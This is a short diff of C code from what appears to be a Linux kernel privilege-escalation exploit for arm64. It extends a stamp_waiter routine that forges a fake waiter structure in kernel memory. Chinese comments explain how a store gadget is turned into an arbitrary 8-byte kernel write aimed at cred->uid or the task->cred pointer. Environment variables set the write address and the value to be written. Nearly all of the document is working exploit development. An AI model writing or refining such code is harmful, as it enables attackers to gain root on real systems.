@@ -2511,6 +2511,9 @@ static void stamp_waiter(void)
                 (unsigned long long)bits, (unsigned long long)waiter, (unsigned long long)lk); mark(_b); }
             if (fs) free(fs); g_w_stamped = 1; __sync_synchronize(); return; }
         *(uint64_t *)(fw + 0x08) = (target - 8ULL) | (getenv("G12_MC_BLACK") ? 1ULL : 0ULL);
+        if (getenv("G12_PS_VAL_BITSREL"))
+            *(uint64_t *)(fw + 0x10) = bits + (uint64_t)strtoull(getenv("G12_PS_VAL_BITSREL"), NULL, 0);
+        else
         *(uint64_t *)(fw + 0x10) = getenv("G12_PS_RIGHT_ABS")
             ? (uint64_t)strtoull(getenv("G12_PS_RIGHT_ABS"), NULL, 0) : 0;   /* ★A539: 子节点哨兵 */
         *(uint64_t *)(fw + 0x18) = getenv("G12_PS_LEFT_ABS")
@@ -2538,7 +2541,11 @@ static void stamp_waiter(void)
         /* ★A559: KP1951 证明 +0x80 的 `str x10,[x8]` 中 x8 取自 prio 槽、x10 取自 parent_color 槽
          * ⇒ 把目标地址写进 prio 槽、把要写的值写进 parent_color 槽 = 任意 8 字节写。
          * G12_PS_WADDR_MYCRED=1 ⇒ 目标 = g_my_cred + 4（cred->uid）。 */
-        if (getenv("G12_PS_WADDR_ABS")) {
+        /* ★A562: 写目标 = g_task + off（例如 0x7f8 = task->cred 指针字段） */
+        if (getenv("G12_PS_WADDR_TASKREL") && g_task) {
+            *(uint64_t *)(fw + (_tri ? 0x20 : (_sw ? 0x40 : 0x48))) =
+                (uint64_t)g_task + (uint64_t)strtoull(getenv("G12_PS_WADDR_TASKREL"), NULL, 0);
+        } else if (getenv("G12_PS_WADDR_ABS")) {
             *(uint64_t *)(fw + (_tri ? 0x20 : (_sw ? 0x40 : 0x48))) = (uint64_t)strtoull(getenv("G12_PS_WADDR_ABS"), NULL, 0);
         } else if (getenv("G12_PS_WADDR_MYCRED") && g_my_cred) {
             *(uint64_t *)(fw + (_tri ? 0x20 : (_sw ? 0x40 : 0x48))) = (uint64_t)g_my_cred + 4ULL;
